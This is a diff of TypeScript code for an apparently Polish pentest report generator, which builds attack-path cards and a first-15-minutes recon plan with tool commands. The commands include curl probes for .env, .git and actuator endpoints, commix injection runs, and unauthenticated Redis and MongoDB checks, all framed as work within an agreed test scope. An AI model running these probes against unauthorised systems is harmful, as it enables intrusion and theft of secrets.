-  const outro = `<i>Aktywne narzędzia (ffuf/dirsearch/feroxbuster/katana/nikto/nuclei/WPScan/hydra/sqlmap/dalfox/commix/masscan) uruchamiaj wyłącznie w uzgodnionym zakresie (RoE) i z kontrolowanym tempem — bez brute-force, DoS i bez pobierania danych. Pełny tok pracy w Burp Suite i plan testów dla poszczególnych technologii znajdują się w kolejnych sekcjach tej karty; skrót narzędzi jest też w karcie Priorytety.</i>`;
+  const outro = `<i>Aktywne narzędzia (ffuf/dirsearch/feroxbuster/katana/nikto/nuclei/WPScan/hydra/sqlmap/dalfox/commix/masscan) uruchamiaj wyłącznie w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE) i z kontrolowanym tempem — bez brute-force, DoS i bez pobierania danych. Pełny tok pracy w Burp Suite i plan testów dla poszczególnych technologii znajdują się w kolejnych sekcjach tej karty; skrót narzędzi jest też w karcie Priorytety.</i>`;
   return `${intro}<br><br>${cards.join("<br><br>")}<br><br>${outro}`;
 }
 function buildPriorities(f: Facts): Card | null {
@@ -9784,7 +9920,7 @@ function buildPriorities(f: Facts): Card | null {
   const endpoints = f.pageInfo?.endpoints || [];
   if (endpoints.length) add("low", "Endpointy/API ujawnione w JS", `${endpoints.length} ścieżek, m.in.: ${endpoints.slice(0, 8).join(", ")}${f.pageInfo?.jsFiles?.length ? `\nPliki JS przeanalizowane: ${f.pageInfo.jsFiles.length} (${f.pageInfo.jsFiles.map(j => j.url.split("/").pop()).slice(0, 5).join(", ")})` : ""}`, "Sprawdź autoryzację, walidację i rate limiting na ujawnionych endpointach. Burp Suite: wyślij endpointy do Intrudera (test IDOR/PUT/DELETE po zmianie tokenu) i do Repeatera z payloadami z sekcji exploitów. Kali: katana (crawl JS), ffuf/dirsearch (odkrywanie ścieżek), Autorize.");
   const jsParams = f.pageInfo?.params || [];
-  if (jsParams.length) add("low", "Parametry z JS i formularzy do testów", `${jsParams.length} parametrów: ${jsParams.slice(0, 20).join(", ")}${jsParams.length > 20 ? " …" : ""}`, "Dla każdego parametru sprawdź walidację i kontekst: XSS (dalfox / Burp Repeater), wstrzyknięcia poleceń (commix — tylko w RoE), SQLi/NoSQLi (sqlmap), SSRF/otwarte przekierowanie (Collaborator / interactsh-client).");
+  if (jsParams.length) add("low", "Parametry z JS i formularzy do testów", `${jsParams.length} parametrów: ${jsParams.slice(0, 20).join(", ")}${jsParams.length > 20 ? " …" : ""}`, "Dla każdego parametru sprawdź walidację i kontekst: XSS (dalfox / Burp Repeater), wstrzyknięcia poleceń (commix — tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE)), SQLi/NoSQLi (sqlmap), SSRF/otwarte przekierowanie (Collaborator / interactsh-client).");
   if (f.pageInfo?.jsLibraries?.length) add("medium", "Biblioteki JS z wersją (analiza treści plików)", `${f.pageInfo.jsLibraries.slice(0, 15).join(", ")}${f.pageInfo.jsLibraries.length > 15 ? " …" : ""}`, "Stare wersje bibliotek frontendowych mają znane CVE (jQuery, Bootstrap, Angular, React, Lodash) — porównaj z NVD/OSV/Retire.js i zaktualizuj; w Burpie sprawdź, czy wersja odpowiada faktycznie ładowanemu plikowi.");
   if (f.pageInfo?.subpages?.length) add("info", "Przeanalizowane podstrony same-origin", `${f.pageInfo.subpages.length} podstron: ${f.pageInfo.subpages.map(s => `${s.url}${s.forms ? ` (${s.forms} form.)` : ""}`).slice(0, 6).join(", ")}`, "Uwzględnij podstrony w Site map Burpa i sprawdź ich formularze (CSRF, metoda POST dla haseł, action) oraz nowe parametry/endpointy.");
   const recon: string[] = [];
@@ -10049,7 +10185,7 @@ function freeSourceCoverageLines(f: Facts): string {
 function attackSurfaceBrief(f: Facts): string {
   const lines: string[] = [];
   const target = [f.hostname, f.ip].filter(Boolean).join(" / ") || "cel";
-  lines.push(`• Tożsamość celu: ${target}${f.ptr ? ` · PTR: ${f.ptr}` : ""}${f.baseDomain ? ` · domena bazowa: ${f.baseDomain}` : ""}. Traktuj nazwę i IP jako jeden organizm: testuj też sąsiednie hosty z CT/URLScan/reverse IP, jeśli mieszczą się w RoE.`);
+  lines.push(`• Tożsamość celu: ${target}${f.ptr ? ` · PTR: ${f.ptr}` : ""}${f.baseDomain ? ` · domena bazowa: ${f.baseDomain}` : ""}. Traktuj nazwę i IP jako jeden organizm: testuj też sąsiednie hosty z CT/URLScan/reverse IP, jeśli mieszczą się w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE).`);
   const net = [f.asn ? `AS${asnNumber(f.asn)}${f.asnName ? ` (${f.asnName})` : ""}` : "", f.org && f.org !== f.asnName ? `org: ${f.org}` : "", f.prefix ? `prefiks ${f.prefix}` : "", f.country ? `kraj: ${f.country}` : "", f.isp ? `ISP: ${f.isp}` : ""].filter(Boolean);
   if (net.length) lines.push(`• Warstwa sieciowa: ${net.join(" · ")}.${f.rpkiStatus ? ` RPKI: ${f.rpkiStatus}.` : ""}${f.bgpOrigins?.length ? ` Originy BGP: ${f.bgpOrigins.slice(0, 4).join(", ")}${f.bgpMoas ? " (MOAS — sprawdź, czy to planowane multi-homing)" : ""}.` : ""} Wykorzystaj to do zrozumienia zasięgu (CDN vs origin, hosting współdzielony).`);
   const edge = [f.waf ? `WAF: ${f.waf}` : "", f.edgeProvider ? `CDN/edge: ${f.edgeProvider}` : "", f.dnsProvider ? `DNS: ${f.dnsProvider}` : "", f.reverseIpCount !== undefined ? `reverse IP: ${f.reverseIpCount} domen` : ""].filter(Boolean);
@@ -10090,14 +10226,25 @@ function attackSurfaceBrief(f: Facts): string {
   const web = [f.httpTitle ? `tytuł „${f.httpTitle}”` : "", f.serverHeader ? `Server: ${f.serverHeader}` : "", f.poweredBy ? `X-Powered-By: ${f.poweredBy}` : "", f.securityScore !== undefined ? `nagłówki bezp.: ${f.securityScore}%` : "", f.httpFinalUrl ? `finalny URL: ${f.httpFinalUrl}` : ""].filter(Boolean);
   if (web.length) lines.push(`• Warstwa web: ${web.join(" · ")}.${f.httpMethods?.length ? ` Metody HTTP: ${f.httpMethods.join(", ")}.` : ""}${f.openAdminPanels?.length ? ` ⚠️ Panele/Logowania: ${f.openAdminPanels.slice(0, 8).join(", ")}.` : ""}${f.pageInfo?.endpoints?.length ? ` Endpointy z JS: ${f.pageInfo.endpoints.length}.` : ""}${f.pageInfo?.forms ? ` Formularze: ${f.pageInfo.forms} (z hasłem: ${f.pageInfo.passwordForms || 0}).` : ""}${f.corsIssues?.length ? ` CORS: ${f.corsIssues.length} problemów.` : ""}${f.htmlSecrets?.length ? ` 🔴 Sekrety w HTML: ${f.htmlSecrets.length}.` : ""} Mapuj w Burpie (Scope → crawl → Site map) i najpierw sprawdź autoryzację oraz sekrety. Dla każdego endpointu/formularza: przechwyć żądanie w Repeaterze, sprawdź czy wersja aplikacji pasuje do znanego exploitu (searchsploit), a następnie wstrzyknij payload 1:1 i obserwuj różnicę w odpowiedzi/czasie (blind/boolean-based) lub callback (Collaborator).`);
   if (f.exposures?.length) lines.push(`• 🚨 Ujawnione wrażliwe ścieżki/pliki (${f.exposures.length}, walidacja treści): ${f.exposures.slice(0, 8).map(e => `${e.path} [${e.severity}]`).join(", ")}${f.exposures.length > 8 ? " …" : ""}. Priorytet: potwierdź status w Burp Repeaterze/curl, zabezpiecz/zrotuj ujawnione sekrety i usuń artefakty z produkcji.`);
-  if (f.pageInfo?.jsFiles?.length || f.pageInfo?.params?.length || f.pageInfo?.subpages?.length) lines.push(`• Głęboka analiza frontendu: ${[f.pageInfo?.jsFiles?.length ? `${f.pageInfo.jsFiles.length} plików JS` : "", f.pageInfo?.params?.length ? `${f.pageInfo.params.length} parametrów` : "", f.pageInfo?.jsLibraries?.length ? `biblioteki: ${f.pageInfo.jsLibraries.slice(0, 5).join(", ")}` : "", f.pageInfo?.subpages?.length ? `${f.pageInfo.subpages.length} podstron` : ""].filter(Boolean).join(" · ")}. Sprawdź endpointy w Autorize, parametry przez dalfox/commix (w RoE) i biblioteki w Retire.js/NVD.`);
+  if (f.pageInfo?.jsFiles?.length || f.pageInfo?.params?.length || f.pageInfo?.subpages?.length) lines.push(`• Głęboka analiza frontendu: ${[f.pageInfo?.jsFiles?.length ? `${f.pageInfo.jsFiles.length} plików JS` : "", f.pageInfo?.params?.length ? `${f.pageInfo.params.length} parametrów` : "", f.pageInfo?.jsLibraries?.length ? `biblioteki: ${f.pageInfo.jsLibraries.slice(0, 5).join(", ")}` : "", f.pageInfo?.subpages?.length ? `${f.pageInfo.subpages.length} podstron` : ""].filter(Boolean).join(" · ")}. Sprawdź endpointy w Autorize, parametry przez dalfox/commix (w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE)) i biblioteki w Retire.js/NVD.`);
   const infra = [f.certCount !== undefined ? `CT: ${f.certCount} certów${f.certExpired ? ` (wygasłe: ${f.certExpired})` : ""}` : "", f.takeoverDetails?.length ? `takeover: ${f.takeoverDetails.filter(d => d.state === "confirmed").length} potwierdzonych / ${f.takeoverDetails.filter(d => d.state === "dangling").length} dangling` : "", f.zoneTransfer?.length ? `AXFR: ${f.zoneTransfer.length} rekordów` : "", f.discoveredSubdomains?.length ? `subdomeny: ${f.discoveredSubdomains.length}` : "", f.waybackUrls?.length ? `Wayback: ${f.waybackUrls.length} URL-i` : "", f.urlscanScans !== undefined ? `URLScan: ${f.urlscanScans} skanów` : ""].filter(Boolean);
   if (infra.length) lines.push(`• Rekonesans infrastruktury: ${infra.join(" · ")}. Osierocone CNAME i delegacje NS to najszybsza droga do przejęcia; historyczne URL-e i subdomeny często ujawniają zapomniane panele i środowiska testowe.`);
   const mail = [f.spfPolicy ? `SPF: ${f.spfPolicy}` : "", f.dmarcPolicy ? `DMARC: ${f.dmarcPolicy}` : "", f.dkimSelectors?.length ? `DKIM: ${f.dkimSelectors.join(", ")}` : "", f.mtaStsFound ? "MTA-STS ✅" : "", f.caaChecked ? (f.caaRecords?.length ? `CAA: ${f.caaRecords.slice(0, 2).join("; ")}` : "CAA: brak") : ""].filter(Boolean);
-  if (mail.length) lines.push(`• Poczta i domena: ${mail.join(" · ")}.${dmarcPolicyWeak(f) ? " Słaby/brak egzekwowania DMARC = możliwość spoofingu (test wysyłki tylko w RoE)." : ""}${f.caaChecked && !f.caaRecords?.length ? " Brak CAA = każdy publiczny CA może wystawić certyfikat dla domeny." : ""}${f.domainAgeDays !== undefined ? ` Wiek domeny: ${f.domainAgeDays} dni.` : ""}`);
+  if (mail.length) lines.push(`• Poczta i domena: ${mail.join(" · ")}.${dmarcPolicyWeak(f) ? " Słaby/brak egzekwowania DMARC = możliwość spoofingu (test wysyłki tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE))." : ""}${f.caaChecked && !f.caaRecords?.length ? " Brak CAA = każdy publiczny CA może wystawić certyfikat dla domeny." : ""}${f.domainAgeDays !== undefined ? ` Wiek domeny: ${f.domainAgeDays} dni.` : ""}`);
   const intel = [f.otxPulses ? `OTX: ${f.otxPulses} pulsów` : "", f.greynoise?.classification ? `GreyNoise: ${f.greynoise.classification}` : "", f.dnsblListed?.length ? `DNSBL: ${f.dnsblListed.length} wpisów` : "", f.torRelay ? "Tor: tak" : "", f.riskScore !== undefined ? `risk score: ${f.riskScore}` : ""].filter(Boolean);
   if (intel.length) lines.push(`• Threat intel / reputacja: ${intel.join(" · ")}. To kontekst, nie dowód kompromitacji — koreluj z własnymi logami i datami; współdzielony hosting/VPN generuje false positives.`);
-  lines.push("• Zasada pracy: dane pasywne wskazują gdzie patrzeć, nie zastępują testu. Dla każdego ustalenia zapisz: źródło, wersję/hipotezę, komendę/żądanie, czas, odpowiedź i wniosek. Pracuj wyłącznie w uzgodnionym zakresie (RoE), a pełne PoC uruchamiaj najpierw na kopii/labie.");
+  lines.push("• Zasada pracy: dane pasywne wskazują gdzie patrzeć, nie zastępują testu. Dla każdego ustalenia zapisz: źródło, wersję/hipotezę, komendę/żądanie, czas, odpowiedź i wniosek. Pracuj wyłącznie w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE), a pełne PoC uruchamiaj najpierw na kopii/labie.");
+  const hostP = f.hostname || f.ip || "<cel>";
+  const first15: string[] = [];
+  first15.push(`1) (2 min) Potwierdź, że patrzysz na właściwy cel i zapisz metadane: WHOIS/RDAP, ASN, przekierowania, certyfikat TLS na żywo (openssl s_client / testssl.sh) — porównaj z kartą DNS/TLS.`);
+  if (f.kevCves?.length) first15.push(`2) (5 min) KEV: ${f.kevCves.slice(0, 4).join(", ")} — ustal port i wersję usługi (nmap -sV), pobierz PoC z sekcji Podatności i przygotuj nieinwazyjny check.`);
+  else if (f.exposures?.length) first15.push(`2) (5 min) Ujawnione ścieżki: ${f.exposures.slice(0, 3).map(e => e.path).join(", ")} — potwierdź w Repeaterze/curl, nie pobieraj danych hurtowo, zgłoś od razu.`);
+  else if (f.takeoverDetails?.some(d => d.state === "confirmed" || d.state === "dangling")) first15.push(`2) (5 min) Takeover: sprawdź rekordy CNAME/NS dla ${takeoverCount(f)} kandydatów i zweryfikuj własność zasobu hostingowego.`);
+  else if ((f.openPorts || []).length) first15.push(`2) (5 min) Porty: ${f.openPorts!.slice(0, 10).join(", ")} — uruchom nmap -sV -Pn na tych portach i zapisz bannery/wersje.`);
+  else first15.push(`2) (5 min) Rozpoznanie: nmap -sV -Pn -p 80,443,22,3389 ${hostP} · whatweb ${f.httpFinalUrl || `https://${hostP}/`} · curl -skI ${f.httpFinalUrl || `https://${hostP}/`}.`);
+  first15.push(`3) (5 min) Otwórz Burpa: Target → Scope = ${f.httpFinalUrl || `https://${hostP}/`}, przejdź stronę ręcznie (w tym logowanie/formularze) i oznacz w HTTP history endpointy API, parametry, cookies i pliki JS.`);
+  first15.push(`4) (3 min) Zanotuj pierwsze hipotezy i dowody (komenda + czas + odpowiedź). Jeśli w trakcie pojawi się krytyczne ustalenie (KEV, takeover, otwarta baza bez auth, sekret), przerwij planowanie i zgłoś je właścicielowi od razu.`);
+  lines.push("• Plan pierwszych 15 minut (gdy nie wiesz, od czego zacząć):\n" + first15.join("\n"));
   return lines.join("\n");
 }
 /** Dynamiczne ścieżki ataku: dane z celu → hipoteza → narzędzie/komenda → użycie Burp → wymagany dowód. */
@@ -10109,7 +10256,7 @@ function attackPathsHtml(f: Facts): string {
   };
   const conf = (f.takeoverDetails || []).filter(d => d.state === "confirmed");
   const dang = (f.takeoverDetails || []).filter(d => d.state === "dangling");
-  if (conf.length) add(120, "Subdomain takeover — potwierdzony", conf.slice(0, 5).map(d => `${d.host}${d.service ? ` → ${d.service}` : ""}${d.evidence ? ` (${d.evidence})` : ""}`).join(", "), "Przejmujemy kontrolę nad treścią/osadzeniem usługi pod zaufaną subdomeną (phishing, kradzież cookies z domeny nadrzędnej, obejście allowlisty).", `dig +short CNAME <host> · curl -skL https://<host>/ · sprawdź panel usługi hostingowej (tylko własność/RoE)`, "Target → Scope + Site map: dodaj host, sprawdź cookies domeny nadrzędnej i nagłówki CORS; zrzut dowodu z datą.", "odpowiedź HTTP z treścią spoza celu + rekord CNAME wskazujący zwolnioną usługę");
+  if (conf.length) add(120, "Subdomain takeover — potwierdzony", conf.slice(0, 5).map(d => `${d.host}${d.service ? ` → ${d.service}` : ""}${d.evidence ? ` (${d.evidence})` : ""}`).join(", "), "Przejmujemy kontrolę nad treścią/osadzeniem usługi pod zaufaną subdomeną (phishing, kradzież cookies z domeny nadrzędnej, obejście allowlisty).", `dig +short CNAME <host> · curl -skL https://<host>/ · sprawdź panel usługi hostingowej (tylko własność / uzgodnionym zakresie testu (Rules of Engagement, czyli RoE))`, "Target → Scope + Site map: dodaj host, sprawdź cookies domeny nadrzędnej i nagłówki CORS; zrzut dowodu z datą.", "odpowiedź HTTP z treścią spoza celu + rekord CNAME wskazujący zwolnioną usługę");
   else if (dang.length) add(95, "Subdomain takeover — kandydaci (dangling CNAME)", dang.slice(0, 6).map(d => `${d.host}${d.cname ? ` → ${d.cname}` : ""}${d.service ? ` (${d.service})` : ""}`).join(", "), "Jeśli zasób w usłudze hostingowej jest zwolniony, można zarejestrować go i przejąć ruch/nazwę bez dotykania serwera celu.", "dig +short CNAME <host> · dig NXDOMAIN · porównaj z dokumentacją dostawcy (takeoverDocLink)", "Repeater: żądanie do hosta z Host: <host>; sprawdź, czy odpowiedź zawiera stronę parkingu/błąd usługi; porównaj z produkcją.", "CNAME do nieistniejącego zasobu + kontrolowany dowód własności (bez publikowania treści)");
   if (f.kevCves?.length || (f.cveDetails || []).some(c => (c.cvss || 0) >= 9 || (c.epss || 0) >= 0.5)) {
     const cves = (f.cveDetails || []).filter(c => c.kev || (c.cvss || 0) >= 9 || (c.epss || 0) >= 0.5).sort((a, b) => (b.kev ? 1 : 0) - (a.kev ? 1 : 0) || (b.cvss || 0) - (a.cvss || 0) || (b.epss || 0) - (a.epss || 0)).slice(0, 6);
@@ -10126,7 +10273,7 @@ function attackPathsHtml(f: Facts): string {
     const expList = f.exposures.slice(0, 5);
     add(105, `Ujawnione wrażliwe ścieżki/pliki (${f.exposures.length})`, expList.map(e => `${e.path} [${e.severity}] — ${e.title}`).join(" | ") + (f.exposures.length > 5 ? ` … +${f.exposures.length - 5}` : ""), "Publiczny artefakt (.git, .env, backup, actuator, phpinfo, panel) ujawnia kod, sekrety lub dane dostępowe i może prowadzić do przejęcia aplikacji albo danych.", `curl -skI https://${host}/.git/HEAD · curl -skI https://${host}/.env · curl -skI https://${host}/actuator/env`, "Repeater: GET na potwierdzoną ścieżkę — zapisz status, nagłówki i krótki zredagowany fragment; sprawdź dostęp bez uwierzytelnienia; nie pobieraj hurtowo baz/danych.", "odpowiedź z walidowanym artefaktem (zredagowany fragment + nagłówki) i potwierdzenie ścieżki w Repeaterze");
   }
-  if (f.openAdminPanels?.length) add(82, "Publiczne panele administracyjne / logowania", f.openAdminPanels.slice(0, 10).join(", "), "Panel bez MFA/allowlisty IP lub ze słabą polityką haseł prowadzi do przejęcia konta uprzywilejowanego i dalszego ruchu bocznego.", `curl -skIL https://${host}/<panel> · nmap -sV -p <port> ${host} · whatweb <panel> · sprawdź wersję panelu i znane CVE`, "Proxy → Intercept logowania: metoda, HTTPS, token CSRF, komunikaty błędów (enumeracja), cookies, MFA/lockout; Sequencer dla tokenów sesyjnych; bez brute-force poza RoE.", "żądanie logowania i odpowiedź, dowód braku MFA/lockoutu, porównanie Set-Cookie przed/po logowaniu");
+  if (f.openAdminPanels?.length) add(82, "Publiczne panele administracyjne / logowania", f.openAdminPanels.slice(0, 10).join(", "), "Panel bez MFA/allowlisty IP lub ze słabą polityką haseł prowadzi do przejęcia konta uprzywilejowanego i dalszego ruchu bocznego.", `curl -skIL https://${host}/<panel> · nmap -sV -p <port> ${host} · whatweb <panel> · sprawdź wersję panelu i znane CVE`, "Proxy → Intercept logowania: metoda, HTTPS, token CSRF, komunikaty błędów (enumeracja), cookies, MFA/lockout; Sequencer dla tokenów sesyjnych; bez brute-force poza uzgodnionym zakresem testu (Rules of Engagement, czyli RoE).", "żądanie logowania i odpowiedź, dowód braku MFA/lockoutu, porównanie Set-Cookie przed/po logowaniu");
   const critP = (f.portDetails || []).filter(p => portInfo(p.port).risk === "critical");
   const highP = (f.portDetails || []).filter(p => portInfo(p.port).risk === "high");
   if (critP.length) add(86, "Krytycznie ryzykowne usługi na otwartych portach", critP.map(p => `${portLabel(p.port)}${p.product ? ` (${p.product}${p.version ? ` ${p.version}` : ""})` : ""}`).join(", "), "Anonimowy dostęp do API/bazy/monitoringu lub domyślne dane logowania mogą dać bezpośredni dostęp do danych lub wykonania kodu.", critP.slice(0, 6).map(p => `${PORT_COMMANDS[p.port] || PORT_TEST_HINTS[portInfo(p.port).category] || `curl -sk http://${host}:${p.port}/`}`.replace(/\{port\}/g, String(p.port)).replace(/\{host\}/g, host)).join(" · "), "dla portów HTTP: Repeater — GET /, /version, /metrics, API bez uwierzytelnienia; sprawdź nagłówki i treść odpowiedzi; zapisz dokładny URL i status.", "odpowiedź usługi bez uwierzytelnienia (status 200 + body/wersja) lub banner potwierdzający podatną wersję");
@@ -10140,11 +10287,17 @@ function attackPathsHtml(f: Facts): string {
   if (f.corsIssues?.length) add(58, "Błędna konfiguracja CORS", f.corsIssues.slice(0, 4).join("; "), "Odbicie obcego Origin z credentials pozwala stronie atakującej czytać odpowiedzi API w kontekście ofiary.", `curl -skI -H 'Origin: https://evil.example' https://${host}/`, "Repeater: dodaj Origin: https://evil.example i Origin: null; sprawdź ACAO + ACAC; powtórz na endpointach API z pętli JS.", "odpowiedź z Access-Control-Allow-Origin odbijającym obcy Origin i Access-Control-Allow-Credentials: true");
   if (f.cookieIssues?.length) add(47, "Cookies bez flag / problemy sesji", f.cookieIssues.slice(0, 6).join("; "), "Brak Secure/HttpOnly/SameSite ułatwia kradzież sesji przez XSS/MITM lub CSRF; brak rotacji po logowaniu umożliwia session fixation.", `curl -skI https://${host}/ | grep -i set-cookie`, "Intercept logowania + HTTP history: porównaj Set-Cookie przed/po logowaniu i wylogowaniu; Sequencer dla losowości tokenu; Repeater z usuniętym/zmienionym cookie.", "para Set-Cookie przed/po + ocena flag i rotacji");
   if (f.pageInfo?.endpoints?.length || f.pageInfo?.forms || f.pageInfo?.params?.length) add(44, "Endpointy API, parametry i formularze ujawnione w JS/HTML", `${f.pageInfo?.endpoints?.length || 0} endpointów · ${f.pageInfo?.params?.length || 0} parametrów · ${f.pageInfo?.forms || 0} formularzy (z hasłem: ${f.pageInfo?.passwordForms || 0})${f.pageInfo?.subpages?.length ? ` · ${f.pageInfo.subpages.length} podstron` : ""}`, "Brak autoryzacji per obiekt (IDOR/BOLA), masowe przypisanie pól, XSS/wstrzyknięcia lub walidacja tylko po stronie klienta.", `katana -u https://${host}/ -js-crawl -depth 2 · dalfox url "<URL-z-parametrem-z-Burpa>" · commix --url="<URL-z-parametrem>" --batch`, "Autorize (sesja A/B) + Param Miner (ukryte parametry) + Repeater na każdy endpoint; testuj zmiany method/body/role; Collaborator/interactsh-client dla pól URL/webhook.", "odpowiedź z danymi obiektu B dla sesji A lub akceptacja nieoczekiwanego pola/metody");
-  if ((f.openPorts || []).some(p => [22, 3389, 5900, 5985, 5986].includes(p))) add(55, "Zdalny dostęp (SSH/RDP/VNC/WinRM)", (f.openPorts || []).filter(p => [22, 3389, 5900, 5985, 5986].includes(p)).join(", ") + " TCP", "Publicznie wystawiony zdalny dostęp bywa celem credential stuffing, exploited CVE i ruchu bocznego po przejęciu konta.", `ssh-audit ${host} · nmap -sV -Pn -p 22,3389,5900,5985,5986 ${host} · rdp-sec-check/sslscan dla 3389`, "dla WinRM/HTTP: Repeater — sprawdź /wsman i wymaganie auth; nie wykonuj prób haseł poza kontami testowymi w RoE.", "banner/wersja + informacja o MFA/allowliście/NLA (bez prób brute-force)");
+  if ((f.openPorts || []).some(p => [22, 3389, 5900, 5985, 5986].includes(p))) add(55, "Zdalny dostęp (SSH/RDP/VNC/WinRM)", (f.openPorts || []).filter(p => [22, 3389, 5900, 5985, 5986].includes(p)).join(", ") + " TCP", "Publicznie wystawiony zdalny dostęp bywa celem credential stuffing, exploited CVE i ruchu bocznego po przejęciu konta.", `ssh-audit ${host} · nmap -sV -Pn -p 22,3389,5900,5985,5986 ${host} · rdp-sec-check/sslscan dla 3389`, "dla WinRM/HTTP: Repeater — sprawdź /wsman i wymaganie auth; nie wykonuj prób haseł poza kontami testowymi w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE).", "banner/wersja + informacja o MFA/allowliście/NLA (bez prób brute-force)");
   if (f.waf || f.edgeProvider) add(36, "Obejście WAF/CDN i dostęp do originu", [f.waf && `WAF: ${f.waf}`, f.edgeProvider && `edge: ${f.edgeProvider}`].filter(Boolean).join(" · "), "Bezpośredni origin może nie mieć reguł WAF; historia DNS/certyfikatów/subdomen często ujawnia adres IP originu.", "dig +short A <subdomeny> · crt.sh · SecurityTrails/URLScan (historia) · curl --resolve <host>:443:<ip-origin> https://<host>/", "Repeater: porównaj odpowiedzi dla Host/X-Forwarded-Host i bezpośredniego IP; testuj cache poisoning i routing; nie fuzzuj agresywnie.", "różnica odpowiedzi/statusu między CDN a originem lub potwierdzenie braku filtrów na originie");
-  if (dmarcPolicyWeak(f) || spfPolicyPermissive(f.spfPolicy)) add(38, "Spoofing poczty (SPF/DMARC)", `SPF: ${f.spfPolicy || "brak"} · DMARC: ${f.dmarcPolicy || "brak"}`, "Brak egzekwowania DMARC lub permisywny SPF pozwala wysyłać wiadomości podszywające się pod domenę — ryzyko phishingu wobec klientów/pracowników.", `dig +short TXT ${f.hostname || host} · dig +short TXT _dmarc.${f.hostname || host}`, "Burp nie testuje poczty — użyj Collaboratora/reguł poczty tylko w RoE; udokumentuj rekordy TXT jako dowód konfiguracji.", "rekordy SPF/DMARC + wynik analizy (bez wysyłki phishingu poza RoE)");
+  if (dmarcPolicyWeak(f) || spfPolicyPermissive(f.spfPolicy)) add(38, "Spoofing poczty (SPF/DMARC)", `SPF: ${f.spfPolicy || "brak"} · DMARC: ${f.dmarcPolicy || "brak"}`, "Brak egzekwowania DMARC lub permisywny SPF pozwala wysyłać wiadomości podszywające się pod domenę — ryzyko phishingu wobec klientów/pracowników.", `dig +short TXT ${f.hostname || host} · dig +short TXT _dmarc.${f.hostname || host}`, "Burp nie testuje poczty — użyj Collaboratora/reguł poczty tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE); udokumentuj rekordy TXT jako dowód konfiguracji.", "rekordy SPF/DMARC + wynik analizy (bez wysyłki phishingu poza uzgodnionym zakresem testu (Rules of Engagement, czyli RoE))");
   if ((f.discoveredSubdomains?.length || 0) + (f.waybackUrls?.length || 0) + (f.urlscanScans || 0) > 0) add(46, "Historyczne hosty, URL-e i skany", [f.discoveredSubdomains?.length ? `${f.discoveredSubdomains.length} subdomen` : "", f.waybackUrls?.length ? `${f.waybackUrls.length} URL-i Wayback` : "", f.urlscanScans !== undefined ? `${f.urlscanScans} skanów URLScan` : "", f.entryPoints?.length ? `${f.entryPoints.length} punktów wejścia` : ""].filter(Boolean).join(" · "), "Zapomniane panele, staging, backupy i stare endpointy często nie mają aktualnych zabezpieczeń i ujawniają dane lub podatne wersje.", `waybackurls ${f.baseDomain || host} | head · dig +short CNAME <subdomena> · curl -skIL https://<host>/`, "Site map: dodaj hosty/URL-e w scope, przejrzyj odpowiedzi 200/401/403, oznacz kolorem; Repeater dla starych endpointów.", "lista aktywnych historycznych ścieżek/hostów z kodem odpowiedzi i dowodem, że należą do celu");
-  if ((f.certExpired || 0) > 0) add(52, "Wygasłe certyfikaty / problemy TLS", `${f.certExpired} wygasłych certyfikatów w CT`, "Wygasły lub źle skonfigurowany TLS może powodować ostrzeżenia i obniżać zaufanie; stare certyfikaty ujawniają historyczne hosty.", `testssl.sh --full ${host}:443 · openssl s_client -connect ${host}:443 -servername ${host} </dev/null 2>/dev/null | openssl x509 -noout -subject -issuer -dates -ext subjectAltName`, "użyj Repeatera do sprawdzenia, czy HSTS i nagłówki są spójne na HTTP/HTTPS i subdomenach; nie wymuszaj downgrade poza RoE.", "wynik testssl/openssl z datami + lista SAN-ów i porównanie z DNS/CT");
+  if ((f.certExpired || 0) > 0) add(52, "Wygasłe certyfikaty / problemy TLS", `${f.certExpired} wygasłych certyfikatów w CT`, "Wygasły lub źle skonfigurowany TLS może powodować ostrzeżenia i obniżać zaufanie; stare certyfikaty ujawniają historyczne hosty.", `testssl.sh --full ${host}:443 · openssl s_client -connect ${host}:443 -servername ${host} </dev/null 2>/dev/null | openssl x509 -noout -subject -issuer -dates -ext subjectAltName`, "użyj Repeatera do sprawdzenia, czy HSTS i nagłówki są spójne na HTTP/HTTPS i subdomenach; nie wymuszaj downgrade poza uzgodnionym zakresem testu (Rules of Engagement, czyli RoE).", "wynik testssl/openssl z datami + lista SAN-ów i porównanie z DNS/CT");
+  const dbPortsOpen = (f.openPorts || []).filter(p => [3306, 5432, 6379, 27017, 9200, 1433, 1521, 5984, 9042, 8086, 7474].includes(p));
+  if (dbPortsOpen.length) add(84, "Publicznie wystawione bazy danych / cache / API danych", dbPortsOpen.join(", ") + " TCP" + (f.portDetails?.length ? ` (${f.portDetails.filter(p => dbPortsOpen.includes(p.port)).map(p => `${p.port}: ${p.product || p.service}${p.version ? ` ${p.version}` : ""}`).join(" · ")})` : ""), "Baza lub cache bez uwierzytelnienia (albo z domyślnymi danymi) daje odczyt, a często też zapis danych — to zwykle najkrótsza droga do wycieku lub eskalacji.", `nmap -sV -Pn -p ${dbPortsOpen.join(",")} ${host} · sprawdź wersję i wymaganie auth (połączenie własnym kontem testowym; bez zgadywania haseł) · przykłady: redis-cli -h ${host} ping · curl -s http://${host}:9200/ · mongosh --quiet "mongodb://${host}:27017" --eval "db.version()"`, "dla portów HTTP (9200/5984/8086/7474): Repeater — GET / lub /_cluster/health i sprawdź, czy odpowiedź 200 zawiera dane bez tokenu; dla pozostałych Burp nie ma zastosowania — dowodem jest banner/wynik z terminala.", "banner/wersja + odpowiedź usługi bez uwierzytelnienia (np. PONG, info o klastrze, wersja bazy) z komendą i czasem.");
